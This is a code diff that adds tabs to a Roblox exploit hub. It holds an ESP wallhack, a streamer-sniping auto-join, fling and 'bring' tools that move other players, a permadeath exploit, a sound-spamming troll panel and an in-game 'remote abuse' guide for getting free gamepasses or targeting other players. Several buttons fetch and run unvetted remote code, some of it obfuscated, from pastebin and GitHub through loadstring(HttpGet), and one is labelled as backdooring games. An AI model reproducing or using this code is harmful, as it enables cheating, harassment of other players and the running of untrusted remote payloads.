+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://126753849"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Full Swing", "Plays Full Swing animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://218504594"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Arm Turbine", "Plays Arm Turbine animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://259438880"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+local PermadeathTab = Window:NewTab("Permadeath")
+local PermadeathSection = PermadeathTab:NewSection("FE Permadeath Script")
+
+    PermadeathSection:NewButton("permadeath", "permanent death", function()
+    local Players = game:GetService("Players")
+local plr = Players.LocalPlayer
+
+local permadeathEnabled = true
+
+local function permadeath()
+if not permadeathEnabled then return end
+
+replicatesignal(plr.ConnectDiedSignalBackend)  
+
+task.wait(Players.RespawnTime + 0.1)  
+
+if permadeathEnabled and plr.Character and plr.Character:FindFirstChild("Humanoid") then  
+    replicatesignal(plr.Character.Humanoid.ServerBreakJoints)  
+end
+
+end
+
+permadeath()
+
+plr.CharacterAdded:Connect(function()
+task.wait(0.05) -- Let it load
+permadeath()
+end)
+end)
+
+local CoolAttachTab = Window:NewTab("CoolAttach")
+local CoolAttachSection = CoolAttachTab:NewSection("CoolAttach")
+
+CoolAttachSection:NewButton("attach", "attaches hats", function()
+    local Players = game:GetService("Players")
+local lp = Players.LocalPlayer
+local char = lp.Character or lp.CharacterAdded:Wait()
+
+local accessorylimbs = {
+    {meshid="rbxassetid://4819740796", textureid="", C0=CFrame.new(), Name="Torso"}, -- Robox
+    {meshid="rbxassetid://4154538250", textureid="", C0=CFrame.Angles(0,0,math.pi/2), Name="Right Leg"}, -- Chile Fedora
+    {meshid="rbxassetid://3656493304", textureid="", C0=CFrame.Angles(0,0,-math.pi/2), Name="Left Leg"}, -- South Korea Fedora
+    {meshid="rbxassetid://4391384843", textureid="", C0=CFrame.Angles(0,0,math.pi/2), Name="Right Arm"}, -- Russia Fedora
+    {meshid="rbxassetid://4094878701", textureid="", C0=CFrame.Angles(0,0,-math.pi/2), Name="Left Arm"}, -- Mexico Fedora
+    {meshid="rbxassetid://4584042059", textureid="", C0=CFrame.Angles(0,0,math.pi/2), Name="Right Leg"}, -- Netherlands Fedora
+}
+
+local function attachHatToLimb(accessory, limbName, cframe)
+    char = lp.Character or lp.CharacterAdded:Wait()
+    local limb = char:FindFirstChild(limbName)
+    if not (accessory and limb) then return end
+
+    local handle = accessory:FindFirstChildWhichIsA("BasePart")
+    if not handle then return end
+
+    handle.Massless = true
+    handle.CanCollide = false
+    handle.Anchored = false
+
+    local ap = Instance.new("AlignPosition", handle)
+    ap.RigidityEnabled = true
+    ap.Mode = Enum.PositionAlignmentMode.OneAttachment
+    ap.Responsiveness = 200
+    ap.MaxForce = math.huge
+
+    local ao = Instance.new("AlignOrientation", handle)
+    ao.RigidityEnabled = true
+    ao.Mode = Enum.OrientationAlignmentMode.OneAttachment
+    ao.Responsiveness = 200
+    ao.MaxTorque = math.huge
+
+    local a1 = Instance.new("Attachment", handle)
+    local a2 = Instance.new("Attachment", limb)
+
+    a1.Name = "HatAtt"
+    a2.Name = "LimbAtt"
+
+    ap.Attachment0 = a1
+    ap.Attachment1 = a2
+    ao.Attachment0 = a1
+    ao.Attachment1 = a2
+
+    a2.CFrame = cframe
+end
+
+for _, accessory in pairs(char:GetChildren()) do
+    if accessory:IsA("Accessory") then
+        local meshPart = accessory:FindFirstChildWhichIsA("BasePart")
+        if meshPart then
+            local meshId = (meshPart.MeshId or (meshPart:FindFirstChild("Mesh") and meshPart.Mesh.MeshId) or ""):match("%d+")
+            local texId = (meshPart.TextureID or ""):match("%d+")
+            for _, data in pairs(accessorylimbs) do
+                if data.meshid:match("%d+") == meshId or data.textureid:match("%d+") == texId then
+                    attachHatToLimb(accessory, data.Name, data.C0)
+                    break
+                end
+            end
+        end
+    end
+end
+end)
+
+local StreamSnipeTab = Window:NewTab("StreamSnipe")
+local StreamSnipeSection = StreamSnipeTab:NewSection("Stream Snipe tools")
+
+StreamSnipeSection:NewButton("Auto Join Target", "Joins streamer automatically", function()
+    loadstring(game:HttpGet("https://pastebin.com/raw/dRxcnrZf"))()
+end)
+
+StreamSnipeSection:NewButton("ESP + Target Finder", "Shows player location on map", function()
+    local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local camera = workspace.CurrentCamera
+local lplr = Players.LocalPlayer
+_G.TeamCheck = false
+
+local espObjects = {}
+
+local function createESP(player)
+    local tracer = Drawing.new("Line")
+    tracer.Thickness = 1
+    tracer.Transparency = 1
+    tracer.Color = Color3.new(1, 1, 1)
+    tracer.Visible = false
+
+    local nameText = Drawing.new("Text")
+    nameText.Size = 13
+    nameText.Center = true
+    nameText.Outline = true
+    nameText.Color = Color3.fromRGB(255, 255, 255)
+    nameText.Visible = false
+
+    local healthBar = Drawing.new("Line")
+    healthBar.Thickness = 4
+    healthBar.Transparency = 1
+    healthBar.Visible = false
+
+    espObjects[player] = {Tracer = tracer, Name = nameText, Health = healthBar}
+
+    local conn
+    conn = RunService.RenderStepped:Connect(function()
+        local char = player.Character
+        if char and char:FindFirstChild("Humanoid") and char:FindFirstChild("HumanoidRootPart") and player ~= lplr and char.Humanoid.Health > 0 then
+            local hrp = char.HumanoidRootPart
+            local screenPos = camera:WorldToViewportPoint(hrp.Position)
+            local healthPercent = math.clamp(char.Humanoid.Health / char.Humanoid.MaxHealth, 0, 1)
+            local teamCheck = _G.TeamCheck and player.TeamColor == lplr.TeamColor
+
+            -- Force Draw even offscreen
+            local posX = math.clamp(screenPos.X, 0, camera.ViewportSize.X)
+            local posY = math.clamp(screenPos.Y, 0, camera.ViewportSize.Y)
+
+            -- Tracer
+            tracer.From = Vector2.new(camera.ViewportSize.X / 2, camera.ViewportSize.Y)
+            tracer.To = Vector2.new(posX, posY)
+            tracer.Visible = not teamCheck
+
+            -- Name
+            nameText.Position = Vector2.new(posX, posY - 25)
+            nameText.Text = player.Name
+            nameText.Visible = not teamCheck
+
+            -- Health Bar
+            local hpBarX = posX - 40
+            local hpBarY = posY - 25
+            healthBar.From = Vector2.new(hpBarX, hpBarY)
+            healthBar.To = Vector2.new(hpBarX + (healthPercent * 30), hpBarY)
+            healthBar.Color = Color3.fromRGB(255 - (healthPercent * 255), healthPercent * 255, 0)
+            healthBar.Visible = not teamCheck
+        else
+            tracer.Visible = false
+            nameText.Visible = false
+            healthBar.Visible = false
+        end
+    end)
+
+    player.AncestryChanged:Connect(function(_, parent)
+        if not parent then
+            tracer:Remove()
+            nameText:Remove()
+            healthBar:Remove()
+            espObjects[player] = nil
+            if conn then conn:Disconnect() end
+        end
+    end)
+end
+
+-- Handle all current and future players
+for _, plr in pairs(Players:GetPlayers()) do
+    if plr ~= lplr then
+        createESP(plr)
+    end
+end
+
+Players.PlayerAdded:Connect(function(plr)
+    if plr ~= lplr then
+        createESP(plr)
+    end
+end)
+end)
+
+StreamSnipeSection:NewButton(" UnESP", "Removes all ESP visuals", function()
+    
+_G.ESPEnabled = false
+
+for _, obj in pairs(espObjects or {}) do
+    for _, element in pairs(obj) do
+        pcall(function()
+            element:Remove()
+        end)
+    end
+end
+
+espObjects = {}
+
+if _G.SpectateTarget and workspace.CurrentCamera then
+    workspace.CurrentCamera.CameraSubject = Players.LocalPlayer.Character:FindFirstChild("Humanoid") or Players.LocalPlayer.Character
+end
+end)
+
+local RequireScriptsTab = Window:NewTab("RequireScripts")
+local RequireScriptsSection = RequireScriptsTab:NewSection("Pastebin Loaders")
+
+RequireScriptsSection:NewButton("Load Pastebin Script", "Executes the pastebin script", function()
+    loadstring(game:HttpGet("https://pastebin.com/raw/dFbSQmR0"))()
+end)
+
+-- Hatless Reanimates Tab
+local HatlessReanimateTab = Window:NewTab("Hatless Reanimate")
+local MelonSection = HatlessReanimateTab:NewSection("To be continued")
+
+local TrollsTab = Window:NewTab("Trolls ")
+local TrollsSection = TrollsTab:NewSection("Trolling scripts")
+
+TrollsSection:NewButton("click Fling Gui", "Yah Yah", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/0Ben1/fe/main/obf_5wpM7bBcOPspmX7lQ3m75SrYNWqxZ858ai3tJdEAId6jSI05IOUB224FQ0VSAswH.lua.txt"))()
+end)
+TrollsSection:NewButton("fe bring gui", "Yah Yah", function()
+  local Players = game:GetService("Players")
+local plrs = Players
+local lp = Players.LocalPlayer
+if not lp then repeat task.wait() until Players.LocalPlayer; lp = Players.LocalPlayer end
+local ws = game:GetService("Workspace")
+local osclock = os.clock
+local cf = CFrame.new
+local v3 = Vector3.new
+local v3_010 = v3(0,1,0)
+local v3_0 = v3(0,0,0)
+local angles = CFrame.Angles
+local twait = task.wait
+local slower = string.lower
+local ssub = string.sub
+
+-- Bring tuning (you can change)
+local speeding = 32
+local maxspeed = 75
+local off = angles(-1.5707963267948966, 0, 0)
+
+-- utility: find child by name+class
+local function gp(p,n,cl)
+    if typeof(p)=="Instance" then
+        for _,v in pairs(p:GetChildren()) do
+            if (v.Name==n) and v:IsA(cl) then
+                return v
+            end
+        end
+    end
+    return nil
+end
+
+-- track other players (keys are player objects)
+local others = {}
+for _,v in pairs(plrs:GetPlayers()) do
+    if v ~= lp then others[v] = true end
+end
+Players.PlayerAdded:Connect(function(plr) others[plr] = true end)
+Players.PlayerRemoving:Connect(function(plr) others[plr] = nil end)
+
+-- fuzzy find player by display/name/partial
+local function findplr(txt)
+    if not txt or txt=="" then return nil end
+    for v in pairs(others) do if v.DisplayName==txt or v.Name==txt then return v end end
+    local lower = slower(txt)
+    for v in pairs(others) do if slower(v.DisplayName)==lower or slower(v.Name)==lower then return v end end
+    local l = #txt
+    for v in pairs(others) do
+        if ssub(v.DisplayName,1,l)==txt or ssub(v.Name,1,l)==txt then return v end
+        if slower(ssub(v.DisplayName,1,l))==lower or slower(ssub(v.Name,1,l))==lower then return v end
+    end
+    return nil
+end
+
+local function notify(txt) print("[BRING] "..tostring(txt)) end
+
+-- your original bring function (unchanged logic)
+local function bring(target)
+    if not target then
+        notify("No target.")
+        return
+    end
+    local c = lp.Character
+    local c1 = target.Character
+    if not (c and c1) then
+        return notify("No character.")
+    end
+    if not (c:IsDescendantOf(ws) and c1:IsDescendantOf(ws)) then
+        return notify("Character not in workspace.")
+    end
+    local hrp = gp(c,"HumanoidRootPart","BasePart")
+    local hrp1 = gp(c1,"HumanoidRootPart","BasePart")
+    if not (hrp and hrp1) then
+        return notify("No HumanoidRootPart.")
+    end
+
+    local fromP = hrp1.CFrame.Position
+    local toP = hrp.CFrame.Position
+    local mag = (fromP - toP).Magnitude - 3
+    local lv = cf(fromP, toP).LookVector
+    local vel = 0
+    local pos = fromP - v3_010*2
+    toP = toP - v3_010*2
+
+    local sine = osclock()
+    local lastsine = sine
+    local way = 0
+    local reachedmaxspeed = false
+    while true do
+        sine = osclock()
+        local deltaTime = sine - lastsine
+        lastsine = sine
+        if reachedmaxspeed then
+            if mag-way < reachedmaxspeed then
+                vel = vel - deltaTime*speeding
+                if vel < 0 then break end
+            end
+        else
+            if way > mag/2 then
+                vel = vel - deltaTime*speeding
+                if vel < 0 then break end
+            else
+                vel = vel + deltaTime*speeding
+                if vel > maxspeed then
+                    reachedmaxspeed = way
+                    vel = maxspeed
+                end
+            end
+        end
+        way = way + vel*deltaTime
+        if not hrp:IsGrounded() then
+            hrp.CFrame = cf(pos + lv*way, toP) * off
+            hrp.Velocity = lv * (vel+1)
+            hrp.RotVelocity = v3_0
+        end
+        twait()
+    end
+    hrp.CFrame = cf(toP)
+    hrp.Velocity = v3_0
+    hrp.RotVelocity = v3_0
+    notify("Done.")
+end
+
+-- ===== GUI =====
+local gui = Instance.new("ScreenGui")
+gui.Name = "BringGUI_small"
+gui.ResetOnSpawn = false
+gui.Parent = lp:WaitForChild("PlayerGui")
+
+local frame = Instance.new("Frame", gui)
+frame.Size = UDim2.new(0, 240, 0, 140)
+frame.Position = UDim2.new(0.5, -120, 0.5, -70)
+frame.BackgroundColor3 = Color3.fromRGB(20,20,20)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Draggable = true
+local frameCorner = Instance.new("UICorner", frame)
+frameCorner.CornerRadius = UDim.new(0, 12)
+
+-- username textbox
+local UsernameBox = Instance.new("TextBox", frame)
+UsernameBox.Size = UDim2.new(1, -70, 0, 30)
+UsernameBox.Position = UDim2.new(0, 10, 0, 10)
+UsernameBox.PlaceholderText = "Enter username or select from list"
+UsernameBox.Text = ""
+UsernameBox.ClearTextOnFocus = false
+UsernameBox.BackgroundColor3 = Color3.fromRGB(80,80,80)
+UsernameBox.TextColor3 = Color3.new(1,1,1)
+UsernameBox.TextScaled = false
+UsernameBox.Font = Enum.Font.SourceSans
+local boxCorner = Instance.new("UICorner", UsernameBox)
+boxCorner.CornerRadius = UDim.new(0,8)
+
+-- toggle button (arrow) for list
+local toggleBtn = Instance.new("TextButton", frame)
+toggleBtn.Size = UDim2.new(0, 48, 0, 30)
+toggleBtn.Position = UDim2.new(1, -58, 0, 10)
+toggleBtn.Text = ""
+toggleBtn.Font = Enum.Font.SourceSansBold
+toggleBtn.TextScaled = true
+toggleBtn.BackgroundColor3 = Color3.fromRGB(60,60,60)
+local toggleCorner = Instance.new("UICorner", toggleBtn)
+toggleCorner.CornerRadius = UDim.new(0,8)
+
+-- player scrolling list (toggleable)
+local PlayerList = Instance.new("ScrollingFrame", frame)
+PlayerList.Size = UDim2.new(1, -20, 0, 62)
+PlayerList.Position = UDim2.new(0, 10, 0, 50)
+PlayerList.BackgroundTransparency = 0
+PlayerList.BackgroundColor3 = Color3.fromRGB(35,35,35)
+PlayerList.ScrollBarThickness = 6
+PlayerList.Visible = true
+local listCorner = Instance.new("UICorner", PlayerList)
+listCorner.CornerRadius = UDim.new(0,8)
+
+local UIListLayout = Instance.new("UIListLayout", PlayerList)
+UIListLayout.Padding = UDim.new(0,4)
+UIListLayout.SortOrder = Enum.SortOrder.LayoutOrder
+
+UIListLayout:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+    PlayerList.CanvasSize = UDim2.new(0, 0, 0, UIListLayout.AbsoluteContentSize.Y + 6)
+end)
+
+-- Bring button
+local BringBtn = Instance.new("TextButton", frame)
+BringBtn.Size = UDim2.new(0, 80, 0, 30)
+BringBtn.Position = UDim2.new(1, -90, 1, -40)
+BringBtn.Text = "BRING"
+BringBtn.Font = Enum.Font.SourceSansBold
+BringBtn.TextScaled = true
+BringBtn.BackgroundColor3 = Color3.fromRGB(200, 20, 20)
+local bringCorner = Instance.new("UICorner", BringBtn)
+bringCorner.CornerRadius = UDim.new(0,8)
+
+-- close/minimize
+local closeBtn = Instance.new("TextButton", frame)
+closeBtn.Size = UDim2.new(0, 20, 0, 20)
+closeBtn.Position = UDim2.new(1, -28, 0, 8)
+closeBtn.Text = ""
+closeBtn.Font = Enum.Font.SourceSans
+closeBtn.TextScaled = true
+closeBtn.BackgroundTransparency = 1
+
+-- Fill list
+local function RefreshList()
+    PlayerList:ClearAllChildren()
+    UIListLayout = Instance.new("UIListLayout", PlayerList)
+    UIListLayout.Padding = UDim.new(0,4)
+    UIListLayout.SortOrder = Enum.SortOrder.LayoutOrder
+
+    for _,v in ipairs(Players:GetPlayers()) do
+        if v ~= lp then
+            local btn = Instance.new("TextButton")
+            btn.Size = UDim2.new(1, -8, 0, 26)
+            btn.BackgroundColor3 = Color3.fromRGB(55,55,55)
+            btn.TextColor3 = Color3.new(1,1,1)
+            btn.Font = Enum.Font.SourceSans
+            btn.TextScaled = true
+            btn.Text = v.Name .. "  [" .. tostring(v.DisplayName) .. "]"
+            btn.LayoutOrder = v.UserId
+            local btnCorner = Instance.new("UICorner", btn)
+            btnCorner.CornerRadius = UDim.new(0,6)
+            btn.Parent = PlayerList
+
+            btn.MouseButton1Click:Connect(function()
+                UsernameBox.Text = v.Name
+                -- stays open now
+            end)
+        end
+    end
+    task.wait(0.02)
+    PlayerList.CanvasSize = UDim2.new(0, 0, 0, UIListLayout.AbsoluteContentSize.Y + 6)
+end
+
+Players.PlayerAdded:Connect(RefreshList)
+Players.PlayerRemoving:Connect(RefreshList)
+
+toggleBtn.MouseButton1Click:Connect(function()
+    PlayerList.Visible = not PlayerList.Visible
+    toggleBtn.Text = PlayerList.Visible and "" or ""
+end)
+
+closeBtn.MouseButton1Click:Connect(function()
+    gui.Enabled = not gui.Enabled
+end)
+
+BringBtn.MouseButton1Click:Connect(function()
+    local targetName = UsernameBox.Text
+    local target = findplr(targetName)
+    if not target then
+        notify("Player not found: "..tostring(targetName))
+        return
+    end
+    pcall(function() bring(target) end)
+end)
+
+RefreshList()
+end)
+
+TrollsSection:NewButton("sound thingy i made", "skibidi", function()
+          local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local UserInputService = game:GetService("UserInputService")
+local StarterGui = game:GetService("StarterGui")
+local SoundService = game:GetService("SoundService")
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SoundPanelGUI"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = player:WaitForChild("PlayerGui")
+
+local mainFrame = Instance.new("Frame")
+mainFrame.Size = UDim2.new(0, 320, 0, 180)
+mainFrame.Position = UDim2.new(0.5, -160, 0.5, -90)
+mainFrame.BackgroundColor3 = Color3.new(0, 0, 0)
+mainFrame.BorderSizePixel = 0
+mainFrame.Parent = screenGui
+
+local outline = Instance.new("UIStroke")
+outline.Parent = mainFrame
+outline.Color = Color3.fromRGB(57, 255, 20)
+outline.Thickness = 3
+outline.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+
+local titleBar = Instance.new("Frame")
+titleBar.Size = UDim2.new(1, 0, 0, 30)
+titleBar.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+titleBar.BorderSizePixel = 0
+titleBar.Parent = mainFrame
+
+local titleText = Instance.new("TextLabel")
+titleText.Text = "Sound panel, by infinite fe(Aura_HimselfHasCome)"
+titleText.Size = UDim2.new(1, -70, 1, 0)
+titleText.BackgroundTransparency = 1
+titleText.TextColor3 = Color3.fromRGB(57, 255, 20)
+titleText.Font = Enum.Font.GothamBold
+titleText.TextSize = 18
+titleText.TextXAlignment = Enum.TextXAlignment.Left
+titleText.TextYAlignment = Enum.TextYAlignment.Center
+titleText.Position = UDim2.new(0, 10, 0, 0)
+titleText.Parent = titleBar
+
+local minimizeBtn = Instance.new("TextButton")
+minimizeBtn.Size = UDim2.new(0, 30, 1, 0)
+minimizeBtn.Position = UDim2.new(1, -70, 0, 0)
+minimizeBtn.BackgroundColor3 = Color3.fromRGB(20, 57, 20)
+minimizeBtn.BorderSizePixel = 0
+minimizeBtn.Text = "_"
+minimizeBtn.TextColor3 = Color3.fromRGB(57, 255, 20)
+minimizeBtn.Font = Enum.Font.GothamBold
+minimizeBtn.TextSize = 22
+minimizeBtn.Parent = titleBar
+
+local closeBtn = Instance.new("TextButton")
+closeBtn.Size = UDim2.new(0, 30, 1, 0)
+closeBtn.Position = UDim2.new(1, -35, 0, 0)
+closeBtn.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+closeBtn.BorderSizePixel = 0
+closeBtn.Text = "X"
+closeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+closeBtn.Font = Enum.Font.GothamBold
+closeBtn.TextSize = 18
+closeBtn.Parent = titleBar
+
+local contentFrame = Instance.new("Frame")
+contentFrame.Size = UDim2.new(1, 0, 1, -30)
+contentFrame.Position = UDim2.new(0, 0, 0, 30)
+contentFrame.BackgroundTransparency = 1
+contentFrame.Parent = mainFrame
+
+local notification = Instance.new("Sound")
+notification.Parent = SoundService
+notification.SoundId = "rbxassetid://9086208751"
+notification.Volume = 5
+notification.Name = "NotificationSound"
+
+local Mute = false
+local Active = false
+
+local function createButton(text, position, parent)
+	local btn = Instance.new("TextButton")
+	btn.Size = UDim2.new(0, 140, 0, 40)
+	btn.Position = position
+	btn.BackgroundColor3 = Color3.fromRGB(20, 57, 20)
+	btn.BorderSizePixel = 0
+	btn.Text = text
+	btn.TextColor3 = Color3.fromRGB(57, 255, 20)
+	btn.Font = Enum.Font.GothamBold
+	btn.TextSize = 18
+	btn.Parent = parent
+	btn.AutoButtonColor = true
+	return btn
+end
+
+local muteBtn = createButton("Mute Game", UDim2.new(0, 10, 0, 10), contentFrame)
+local unmuteBtn = createButton("Unmute Game", UDim2.new(0, 170, 0, 10), contentFrame)
+local annoyingBtn = createButton("Annoying Sound", UDim2.new(0, 10, 0, 60), contentFrame)
+local killServiceBtn = createButton("Kill Sound Service", UDim2.new(0, 170, 0, 60), contentFrame)
+local stopBtn = createButton("Stop", UDim2.new(0, 90, 0, 110), contentFrame)
+
+local function muteSounds()
+	for _, sound in next, workspace:GetDescendants() do
+		if sound:IsA("Sound") then
+			sound:Stop()
+		end
+	end
+end
+
+local function playSounds()
+	for _, sound in next, workspace:GetDescendants() do
+		if sound:IsA("Sound") then
+			sound:Play()
+		end
+	end
+end
+
+local function muteGame()
+	Mute = true
+	while Mute do
+		task.wait()
+		muteSounds()
+	end
+end
+
+local function unmuteGame()
+	Mute = false
+end
+
+local function annoyingSound()
+	playSounds()
+end
+
+Active = true
+local function killSoundService(waitTime)
+	waitTime = tonumber(waitTime) or 0.5
+	while Active do
+		task.wait(waitTime)
+		playSounds()
+	end
+end
+
+local function stopKillSoundService()
+	Active = false
+end
+
+muteBtn.MouseButton1Click:Connect(function()
+	if not Mute then
+		spawn(muteGame)
+	end
+end)
+
+unmuteBtn.MouseButton1Click:Connect(function()
+	unmuteGame()
+end)
+
+annoyingBtn.MouseButton1Click:Connect(function()
+	annoyingSound()
+end)
+
+killServiceBtn.MouseButton1Click:Connect(function()
+	if not Active then
+		Active = true
+		spawn(function() killSoundService(0.5) end)
+	end
+end)
+
+stopBtn.MouseButton1Click:Connect(function()
+	stopKillSoundService()
+end)
+
+notification:Play()
+StarterGui:SetCore("SendNotification", {
+	Title = "gjmb0181";
+	Text = "Aura_HimselfHasCome(Roblox), Made By infinite fe";
+	Icon = "";
+	Duration = 10;
+	Button1 = "alr";
+})
+
+local dragging = false
+local dragInput, mousePos, framePos
+
+titleBar.InputBegan:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		mousePos = input.Position
+		framePos = mainFrame.Position
+
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+titleBar.InputChanged:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+		dragInput = input
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if input == dragInput and dragging then
+		local delta = input.Position - mousePos
+		mainFrame.Position = UDim2.new(
+			framePos.X.Scale,
+			framePos.X.Offset + delta.X,
+			framePos.Y.Scale,
+			framePos.Y.Offset + delta.Y
+		)
+	end
+end)
+
+minimizeBtn.MouseButton1Click:Connect(function()
+	if contentFrame.Visible then
+		contentFrame.Visible = false
+		mainFrame.Size = UDim2.new(0, 320, 0, 30)
+	else
+		contentFrame.Visible = true
+		mainFrame.Size = UDim2.new(0, 320, 0, 180)
+	end
+end)
+
+closeBtn.MouseButton1Click:Connect(function()
+	screenGui:Destroy()
+end)
+
+task.spawn(function()
+	while screenGui.Parent do
+		task.wait(0.5)
+		local setting = SoundService.RespectFilteringEnabled
+		if setting == true then
+			print("RespectFilteringEnabled(RFE) : true")
+		else
+			print("RespectFilteringEnabled(RFE) : false")
+		end
+	end
+end)
+end)
+
+local BackDoorStuffTab = Window:NewTab("Back Door Scripts and Scanners")
+local ScannersSection = BackDoorStuffTab:NewSection("Scanners")
+
+ScannersSection:NewButton("lolal hub++", "nice. backdoors games", function()
+loadstring(game:HttpGet("https://pastebin.com/raw/dFbSQmR0"))()
+end)
+
+local HelperScriptsTab = Window:NewTab("scripting helpers")
+local ExpanitorySection = HelperScriptsTab:NewSection("Explanatory G.U.I s")
+
+ExpanitorySection:NewButton("A Gui that explains remote abuse ", "why u click me dude :c", function()
+-- âœ… Make a simple read-only, scrollable, draggable GUI for your remote abuse guide
+
+local Players = game:GetService("Players")
+local lp = Players.LocalPlayer
+local PlayerGui = lp:FindFirstChildOfClass("PlayerGui") or lp:WaitForChild("PlayerGui")
+
+-- ðŸ“Œ Create ScreenGui
+local gui = Instance.new("ScreenGui")
+gui.Name = "RemoteAbuseGuide"
+gui.ResetOnSpawn = false
+gui.Parent = PlayerGui
+
+-- ðŸ“Œ Create main frame (draggable)
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 500, 0, 300)
+frame.Position = UDim2.new(0.5, -250, 0.5, -150)
+frame.BackgroundColor3 = Color3.fromRGB(25, 25, 25)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Draggable = true
+frame.Parent = gui
+
+-- ðŸ“Œ Add a title
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 30)
+title.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.Text = "ðŸ“œ Remote Abuse Guide"
+title.Font = Enum.Font.SourceSansBold
+title.TextSize = 18
+title.Parent = frame
+
+-- ðŸ“Œ Add scrollable TextBox
+local scroll = Instance.new("ScrollingFrame")
+scroll.Size = UDim2.new(1, 0, 1, -30)
+scroll.Position = UDim2.new(0, 0, 0, 30)
+scroll.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+scroll.BorderSizePixel = 0
+scroll.CanvasSize = UDim2.new(0, 0, 2, 0) -- make big enough to scroll
+scroll.ScrollBarThickness = 8
+scroll.Parent = frame
+
+local textBox = Instance.new("TextBox")
+textBox.Size = UDim2.new(1, -10, 1, 0)
+textBox.Position = UDim2.new(0, 5, 0, 0)
+textBox.BackgroundTransparency = 1
+textBox.TextColor3 = Color3.fromRGB(220, 220, 220)
+textBox.TextXAlignment = Enum.TextXAlignment.Left
+textBox.TextYAlignment = Enum.TextYAlignment.Top
+textBox.Font = Enum.Font.Code
+textBox.TextSize = 16
+textBox.MultiLine = true
+textBox.TextWrapped = false
+textBox.ClearTextOnFocus = false
+textBox.TextEditable = false
+textBox.Text = [[
+To remote abuse do:
+game.ReplicatedStorage.RemoteName.RemoteName:FireServer()
+
+ If you invoke it, do something like with ARGS:
+local remote = game.Workspace:WaitForChild("GamepassFree")
+
+local ARGS = {
+    workspace.GamepassFree, -- (the instance)
+    "GivePass", -- (maybe a command)
+    12345 -- (like DamageEvent example)
+}
+
+workspace.Remote.RemoteFunction:InvokeServer(unpack(ARGS))
+
+âœ… Or without ARGS:
+workspace.Remote.RemoteFunction:InvokeServer(
+    workspace.GamepassFree,
+    "GivePass",
+    12345
+)
+
+âœ… If it's a RemoteEvent:
+game.RemoteEvent.RemoteEvent:FireServer()
+
+If the dev is sloppy, you can try targeting other players:
+game.RemoteEvent.RemoteEvent:FireServer("brovibes", 999)
+or
+game.RemoteEvent.RemoteEvent:FireServer("brovibes")
+
+ðŸ”¥ All depends if server checks trust.
+]]
+
+textBox.Parent = scroll
+end)
+
+local ScriptsSection = HelperScriptsTab:NewSection("Scripts that probably help, idk")
+
+ScriptsSection:NewButton("self kill lol", "why u click me dude :c", function()
+local p = game.Players.LocalPlayer
+local c = p.Character
+local h = c:FindFirstChild("Humanoid")
+
+h.Health = 0
+end)
+
+local GamesTab = Window:NewTab("Games")
+local DoorsSection = GamesTab:NewSection("Doors")
+
+DoorsSection:NewButton(
+    "Doors revive script",
+    "tf u think it does dawg 💀",
+    function()
+        print("bals. i like fart")
+    end)
+    
+    local AdminTab = Window:NewTab("Admin")
+local AdminSection = AdminTab:NewSection("Admin")
+
+AdminSection:NewButton(
+    "Quirky admin gives admin",
+    "tf u think it does dawg 💀",
+    function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-QuirkyCMD-FE-admin-8667"))()
+    end)
+    
+  local HubsTab = Window:NewTab("Hubs")
+local HubsSection = AdminTab:NewSection("Hubs")
+
+HubsSection:NewButton(
+    "GhostHub 😈",
+    "tf u think it does dawg 💀",
+    function()
+        loadstring(game:HttpGet('https://raw.githubusercontent.com/GhostPlayer352/Test4/main/GhostHub'))()
+    end)  
